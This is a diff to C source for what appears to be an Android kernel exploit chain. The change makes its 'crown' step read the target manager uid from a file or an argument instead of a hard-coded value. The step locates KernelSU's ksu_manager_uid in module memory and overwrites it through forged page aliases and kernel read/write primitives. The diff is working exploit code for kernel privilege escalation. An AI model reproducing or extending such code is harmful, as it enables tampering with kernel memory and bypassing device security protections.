@@ -107,6 +107,121 @@ static int g_adbd_fd = 2;
 #define LOGE(fmt, ...) LOGI("ERR " fmt, ##__VA_ARGS__)
 #define DIE_IF(cond, fmt, ...) do { if (cond) { LOGE(fmt, ##__VA_ARGS__); exit(2); } } while (0)
 
+/* ---- dynamic manager UID (ksu-uapi5 ticket 01) ----
+ * The crown target used to be compiled in as 10239. A manager reinstall
+ * changes the app uid, so the host now writes the current uid (decimal text)
+ * to KSU_MANAGER_UID_FILE before running the chain; argv[4] is the manual
+ * fallback. Both are validated against the Android app-uid range so a
+ * corrupt/stale value can never be written into ksu_manager_uid. */
+#define KSU_MANAGER_UID_FILE "/data/local/tmp/ksu-manager-uid"
+#define KSU_MANAGER_UID_MIN 10000u
+#define KSU_MANAGER_UID_MAX 99999u
+
+static int t37_is_app_uid(uint32_t v)
+{
+	return v >= KSU_MANAGER_UID_MIN && v <= KSU_MANAGER_UID_MAX;
+}
+
+/* Strict decimal parser: optional surrounding whitespace, ASCII digits
+ * only, value in 10000..99999. Returns 0 on success, -1 otherwise. */
+static int t37_parse_manager_uid(const char *s, uint32_t *out)
+{
+	unsigned long long v;
+	char *end = NULL;
+
+	if (!s)
+		return -1;
+	while (*s == ' ' || *s == '\t' || *s == '\r' || *s == '\n')
+		s++;
+	if (*s < '0' || *s > '9')
+		return -1;
+	errno = 0;
+	v = strtoull(s, &end, 10);
+	if (errno != 0 || end == s)
+		return -1;
+	while (*end == ' ' || *end == '\t' || *end == '\r' || *end == '\n')
+		end++;
+	if (*end != '\0')
+		return -1;
+	/* range-test BEFORE narrowing: 4294967306 must not wrap to 10010 */
+	if (v < (unsigned long long)KSU_MANAGER_UID_MIN ||
+	    v > (unsigned long long)KSU_MANAGER_UID_MAX)
+		return -1;
+	if (out)
+		*out = (uint32_t)v;
+	return 0;
+}
+
+/* 1 = parsed, 0 = file missing (ENOENT), -1 = present but invalid/unreadable */
+static int t37_manager_uid_from_file(const char *path, uint32_t *out)
+{
+	FILE *f;
+	char buf[64];
+	size_t n;
+
+	f = fopen(path, "r");
+	if (!f)
+		return errno == ENOENT ? 0 : -1;
+	n = fread(buf, 1, sizeof(buf) - 1, f);
+	if (ferror(f)) {
+		fclose(f);
+		return -1;
+	}
+	fclose(f);
+	buf[n] = '\0';
+	return t37_parse_manager_uid(buf, out) == 0 ? 1 : -1;
+}
+
+/* 1 = resolved (src set to "file"/"argv"), 0 = both sources missing,
+ * -1 = file present but invalid (fatal: do NOT silently mask a bad host
+ * write by falling back to argv). */
+static int t37_resolve_manager_uid(const char *path, const char *argv4,
+				   uint32_t *out, const char **src)
+{
+	int r = t37_manager_uid_from_file(path, out);
+
+	if (r == 1) {
+		if (src)
+			*src = "file";
+		return 1;
+	}
+	if (r < 0)
+		return -1;
+	if (argv4 && t37_parse_manager_uid(argv4, out) == 0) {
+		if (src)
+			*src = "argv";
+		return 1;
+	}
+	return 0;
+}
+
+/* Crown policy for the value currently in ksu_manager_uid:
+ *   SKIP     already the target (idempotent re-run)
+ *   WRITE    KSU_INVALID_UID (first crown)
+ *   RECROWN  a plausible app uid != target (manager reinstall changed uid)
+ *   ABORT    anything else (layout drift; never overwrite blindly) */
+enum t37_crown_action {
+	T37_CROWN_SKIP,
+	T37_CROWN_WRITE,
+	T37_CROWN_RECROWN,
+	T37_CROWN_ABORT,
+};
+
+static enum t37_crown_action t37_crown_decide(uint32_t cur, uint32_t want)
+{
+	if (cur == want)
+		return T37_CROWN_SKIP;
+	if (cur == 0xffffffffu)
+		return T37_CROWN_WRITE;
+	if (t37_is_app_uid(cur))
+		return T37_CROWN_RECROWN;
+	return T37_CROWN_ABORT;
+}
+
+/* Set in main() for physrw mode (the only path that crowns). */
+static uint32_t g_manager_uid;
+static const char *g_manager_uid_src;
+
 static const char *errno_name(int e)
 {
 	switch (e) {
@@ -2097,10 +2212,12 @@ static void t37_physrw_round(void)
 		 * only via throne-tracker (rename hook, absent in this table-hook
 		 * build) or the uid%100000==manager_uid auto-bind (needs a valid
 		 * uid already). Dead ends both — write ksu_manager_uid DIRECTLY
-		 * (u32 @ module .data+0x30 per ko symbol table) = 10239 (uid of
-		 * me.weishu.kernelsu on this install). Readback-closed; the
-		 * pre-value must be 0xffffffff (KSU_INVALID_UID) or already
-		 * 10239 (idempotent re-run). */
+		 * (u32 @ module .data+0x30 per ko symbol table). ksu-uapi5 ticket
+		 * 01 makes the target DYNAMIC: main() resolves it from
+		 * /data/local/tmp/ksu-manager-uid (argv[4] fallback), so a manager
+		 * reinstall no longer needs a probe rebuild. Readback-closed; the
+		 * pre-value must be 0xffffffff (KSU_INVALID_UID), the same uid
+		 * (idempotent re-run), or a plausible app uid (re-crown). */
 		{
 			/* 38-r75: the .data runtime offset is BUILD-DEPENDENT and
 			 * cannot be hand-computed — it shifts whenever .text or
@@ -2116,13 +2233,23 @@ static void t37_physrw_round(void)
 			 * apk_path_hash_list (0x20..0x2f, zero-init), then
 			 * ksu_manager_uid (u32) at +0x30 and root_groups at +0x34.
 			 * So the uid is preceded by exactly 0x30 zero bytes, and its
-			 * value is 0xffffffff (KSU_INVALID_UID) or already 10239.
+			 * value is 0xffffffff (KSU_INVALID_UID), the target uid, or
+			 * the previous manager's app uid (re-crown).
 			 * The scan stays inside the module's own mapped image, so
 			 * every read is of a mapped page (kread of an unmapped
 			 * address would be an Oops). */
+			uint32_t want = g_manager_uid;
 			uint64_t mu = 0;
+			uint64_t mu_stale = 0;	/* re-crown: old app uid candidate */
 			uint64_t scan_off;
 			int n_cand = 0;
+
+			if (!t37_is_app_uid(want)) {
+				LOGI("[physrw] P4.5: crown target uid=%u is "
+				     "not an app uid — ABORT (zero writes)",
+				     want);
+				goto restore;
+			}
 
 			for (scan_off = 0x8000;
 			     scan_off + 12 <= (uint64_t)mod_size; scan_off += 4) {
@@ -2131,7 +2258,15 @@ static void t37_physrw_round(void)
 				if (t37_kread_data(fd, mod_base + scan_off,
 						   &v, 4) != 4)
 					continue;
-				if (v != 0xffffffffu && v != 10239u)
+				/* Accept INVALID (first crown), the target
+				 * (idempotent run), and any plausible app
+				 * uid. The last case is required for
+				 * re-crown: the slot still holds the OLD
+				 * manager uid, which must be found before
+				 * the re-crown branch can log old/new.
+				 * The usage/ngroups discriminator below
+				 * rejects lookalike values. */
+				if (v != 0xffffffffu && !t37_is_app_uid(v))
 					continue;
 				/* Discriminator: .data ends with
 				 *   +0x30 ksu_manager_uid (u32)
@@ -2157,14 +2292,23 @@ static void t37_physrw_round(void)
 					continue;
 
 				LOGI("[physrw] P4.5: candidate #%d @%s "
-				     "(off %s) usage=%u ngroups=%u", n_cand,
-				     u64hex(mod_base + scan_off),
-				     u64hex(scan_off), usage, ngroups);
-				if (!mu)
-					mu = mod_base + scan_off;
+				     "(off %s) value=%u usage=%u ngroups=%u",
+				     n_cand, u64hex(mod_base + scan_off),
+				     u64hex(scan_off), v, usage, ngroups);
+				/* Prefer INVALID/target over a stale uid so a
+				 * stray lookalike never outranks the real
+				 * first-crown slot. */
+				if (v == 0xffffffffu || v == want) {
+					if (!mu)
+						mu = mod_base + scan_off;
+				} else if (!mu_stale) {
+					mu_stale = mod_base + scan_off;
+				}
 				if (++n_cand >= 8)
 					break;
 			}
+			if (!mu)
+				mu = mu_stale;
 			if (!mu) {
 				LOGI("[physrw] P4.5: ksu_manager_uid signature "
 				     "not found in [0x8000,%s) — ABORT "
@@ -2174,19 +2318,29 @@ static void t37_physrw_round(void)
 			LOGI("[physrw] P4.5: ksu_manager_uid located by scan @%s "
 			     "(image off %s)", u64hex(mu), u64hex(mu - mod_base));
 			{
-			uint32_t cur = 0, want = 10239, w_al = 0;
+			uint32_t cur = 0, w_al = 0;
 			uint64_t mu_page = mu & ~0xFFFULL;
 
 			if (t37_kread_data(fd, mu, &cur, 4) == 4)
 				LOGI("[physrw] P4.5: ksu_manager_uid @%s cur=%u",
 				     u64hex(mu), cur);
-			if (cur == want) {
+			switch (t37_crown_decide(cur, want)) {
+			case T37_CROWN_SKIP:
 				LOGI("[physrw] P4.5: already crowned — skip write");
 				goto crown_done;
-			}
-			if (cur != 0xffffffffu) {
-				LOGI("[physrw] P4.5: cur != INVALID — layout "
-				     "drift suspect, ABORT (zero writes)");
+			case T37_CROWN_RECROWN:
+				/* manager reinstall changed the app uid: the
+				 * existing page-alias write path below is
+				 * still valid, just repoint the target. */
+				LOGI("[physrw] P4.5: re-crown old=%u new=%u",
+				     cur, want);
+				break;
+			case T37_CROWN_WRITE:
+				break;
+			default:
+				LOGI("[physrw] P4.5: cur=%u is not "
+				     "INVALID and not an app uid — layout "
+				     "drift suspect, ABORT (zero writes)", cur);
 				goto restore;
 			}
 			/* walk the pte for this exact page (same pmd) */
@@ -2221,8 +2375,10 @@ static void t37_physrw_round(void)
 				     "alias=%s", u64hex(mu_page),
 				     u64hex(pa_mud), u64hex(alias_mud));
 
-				/* alias cross-check: 4B @mu must read 0xffffffff
-				 * through BOTH channels before writing */
+				/* alias cross-check: 4B @mu must read the
+				 * SAME pre-value through BOTH channels
+				 * (0xffffffff on first crown, the old app
+				 * uid on re-crown) before writing */
 				prw_fill_forge(forge40,
 					       prw_virt_to_page(alias_mud),
 					       (uint32_t)(mu & 0xFFF), 5);
@@ -2246,10 +2402,10 @@ static void t37_physrw_round(void)
 					}
 					memcpy(&w_al, big, 4);
 				}
-				if (w_al != 0xffffffffu) {
+				if (w_al != cur) {
 					LOGI("[physrw] P4.5: ALIAS MISMATCH "
-					     "cur=%08x — abort, ZERO WRITES",
-					     w_al);
+					     "cur=%08x alias=%08x — abort, "
+					     "ZERO WRITES", cur, w_al);
 					goto restore;
 				}
 				/* NOP-write path reuse: forge with len=0 then
@@ -2289,13 +2445,15 @@ crown_done:
 				uint32_t kv = 0;
 
 				if (t37_kread_data(fd, mu, &v32, 4) == 4 &&
-				    v32 == 10239)
+				    v32 == want)
 					LOGI("[physrw] P4.5: ksu_manager_uid "
-					     "== 10239 VERIFIED via module "
-					     "mapping <<< MANAGER CROWNED");
+					     "== %u VERIFIED via module "
+					     "mapping <<< MANAGER CROWNED",
+					     want);
 				else
 					LOGI("[physrw] P4.5: verify FAIL "
-					     "(%u) — see lines above", v32);
+					     "(%u, want %u) — see lines above",
+					     v32, want);
 				/* BECOME_MANAGER from uid0 (this process was
 				 * rooted) only replies if from_manager; the
 				 * REAL proof = manager app now shows 工作 */
@@ -4707,6 +4865,27 @@ int main(int argc, char **argv)
 	if (argc > 3) {
 		g_slide_forced = strtoull(argv[3], NULL, 16);
 		LOGI("[t37] slide FORCED from host: %s", u64hex(g_slide_forced));
+	}
+
+	/* ksu-uapi5 ticket 01: physrw is the only mode that crowns the manager.
+	 * Resolve the target uid here so a missing/invalid source fails fast,
+	 * before any root chain work. Missing file -> argv[4]; a PRESENT but
+	 * invalid file is fatal (it means the host wrote garbage). */
+	if (g_mode_physrw) {
+		int ur = t37_resolve_manager_uid(KSU_MANAGER_UID_FILE,
+						 argc > 4 ? argv[4] : NULL,
+						 &g_manager_uid,
+						 &g_manager_uid_src);
+
+		if (ur != 1) {
+			LOGI("[t37] FATAL: manager uid %s (%s%s)",
+			     ur < 0 ? "invalid" : "missing",
+			     KSU_MANAGER_UID_FILE,
+			     argc > 4 ? " / argv[4]" : "");
+			return 4;
+		}
+		LOGI("[physrw] P4.5: crown target uid=%u (source=%s)",
+		     g_manager_uid, g_manager_uid_src);
 	}
 
 	/* boot-anchoring: record uptime at start (same-boot monotonic check) */
